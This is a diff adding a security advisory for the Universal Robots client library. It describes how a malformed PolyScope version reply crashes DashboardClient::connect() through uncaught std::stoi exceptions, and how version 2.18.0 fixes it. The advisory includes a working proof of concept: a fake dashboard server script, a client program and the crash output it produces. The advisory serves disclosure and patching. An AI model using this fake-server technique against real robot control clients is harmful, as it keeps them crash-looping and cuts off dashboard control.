@@ -1,0 +1,35 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-3p5f-xgp2-2hxw",
+  "modified": "2026-12-18T12:17:02Z",
+  "published": "2026-12-18T12:17:02Z",
+  "summary": "Malformed PolyScope version reply causes an uncaught exception in the dashboard client connect()",
+  "details": "### Summary\r\n\r\nIn ur_client_library versions 1.3.0 to 2.17.x, `DashboardClient::connect()` asks the\r\nrobot for its PolyScope version and parses the reply with `VersionInformation::fromString()`.\r\nThat function converted each version component with `std::stoi()` and did not check the\r\ninput. A reply with a non-numeric or very large version component throws\r\n`std::invalid_argument` or `std::out_of_range`. These exceptions are not of the type\r\n`urcl::UrException`, and `connect()` did not catch them. Applications that catch only the\r\ndocumented library exceptions stop with `std::terminate()`. One example is the ROS 2\r\n`dashboard_client` node of the Universal Robots ROS 2 driver. Version 2.18.0 fixes this.\r\n\r\n### Credits\r\nReported by Aditya Gupta  (Attify)\r\n\r\n### Details\r\n\r\nThe dashboard server protocol is plain text over TCP port 29999. After the welcome\r\nmessage, `connect()` sends `PolyscopeVersion` and parses the reply:\r\n\r\n    // DashboardClientImplG5 (2.17.0)\r\n    std::string response = sendAndReceive(\"PolyscopeVersion\");\r\n    std::string version_string = response.substr(response.find(\" \") + 1,\r\n        response.find(\" (\") - response.find(\" \") - 1);\r\n    return VersionInformation::fromString(version_string);\r\n\r\n    // VersionInformation::fromString() (2.17.0)\r\n    info.major = std::stoi(components[0]);\r\n    info.minor = std::stoi(components[1]);\r\n    ...\r\n\r\n`std::stoi()` throws `std::invalid_argument` for a component such as `x`. It throws\r\n`std::out_of_range` for a component such as `99999999999`. In 2.17.0,\r\n`DashboardClientImplG5::connect()` caught only `TimeoutException`. Before 2.5.0,\r\n`DashboardClient::connect()` called `commandPolyscopeVersion()` with no `try` block\r\nat all.\r\n\r\nIn versions 2.5.0 to 2.17.x, the PolyScope X client (`ClientPolicy::POLYSCOPE_X`) has the\r\nsame problem. Its `connect()` passes the `info.version` field of\r\n`/universal-robots/robot-api/openapi.json` to `VersionInformation::fromString()`.\r\n\r\nVersion 2.18.0 (#622) does these things:\r\n\r\n- `VersionInformation::fromString()` accepts only digits in each component, checks the\r\n  range of each component, and accepts only 2 to 4 components. It throws\r\n  `urcl::UrException` for all other input.\r\n- The PolyScope 5 client takes the version token from the reply with more checks.\r\n- `connect()` catches errors from the version query, logs them, disconnects, and\r\n  returns `false`.\r\n\r\n### Proof of concept\r\n\r\nYou do not need a robot. This fake dashboard server sends one malformed version reply:\r\n\r\n    # server.py\r\n    import socket, sys\r\n    reply = sys.argv[1]\r\n    s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\r\n    s.bind((\"127.0.0.1\", 29999)); s.listen(1)\r\n    c, _ = s.accept()\r\n    c.sendall(b\"Connected: Universal Robots Dashboard Server\\n\")\r\n    for line in c.makefile(\"rb\"):\r\n        if line.strip() == b\"PolyscopeVersion\":\r\n            c.sendall(reply.encode() + b\"\\n\")\r\n\r\n    python3 server.py 'URSoftware 5.x.0.0 (Dec 01 2026)'\r\n\r\nClient program:\r\n\r\n    #include <ur_client_library/ur/dashboard_client.h>\r\n    #include <iostream>\r\n\r\n    int main()\r\n    {\r\n      urcl::DashboardClient client(\"127.0.0.1\");\r\n      std::cout << \"connect() returned \" << client.connect() << std::endl;\r\n    }\r\n\r\nWith version 2.17.0, the process stops:\r\n\r\n    terminate called after throwing an instance of 'std::invalid_argument'\r\n      what():  stoi\r\n\r\nWith the reply `URSoftware 99999999999.0.0.0 (Dec 01 2026)`:\r\n\r\n    terminate called after throwing an instance of 'std::out_of_range'\r\n      what():  stoi\r\n\r\nWith version 2.18.0, `connect()` logs an error and returns `false`:\r\n\r\n    ERROR ... Failed to query PolyScope version during dashboard connect: Given string '5.x.0.0' does not conform a version string format.\r\n    connect() returned 0\r\n\r\n### Impact\r\n\r\nThis is a denial of service of the client process (CWE-20, CWE-248). It does not\r\ndisclose data and it does not send commands to the robot. To start the attack, an\r\nattacker must control the reply of the dashboard server. This is possible from an\r\non-path position (the protocol is plain-text TCP), with a device that pretends to be\r\nthe robot at the configured IP address, or with a faulty intermediary.\r\n\r\nThe crash happens in `connect()`. Because of this, an application that restarts and\r\nconnects again crashes again for as long as the attacker controls the replies. The\r\napplication cannot use the dashboard functions during that time. The robot continues\r\nto operate.\r\n\r\nWorkaround: update to 2.18.0 or later. If you cannot update, catch `std::exception`\r\naround `DashboardClient::connect()`, and put the robot and its clients in an isolated\r\nnetwork.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "ur_client_library"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "1.3.0"
+            },
+            {
+              "fixed": "2.18.0"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/UniversalRobots/Universal_Robots_Client_Library/security/advisories/GHSA-3p5f-xgp2-2hxw"
+    }
+  ]
+}
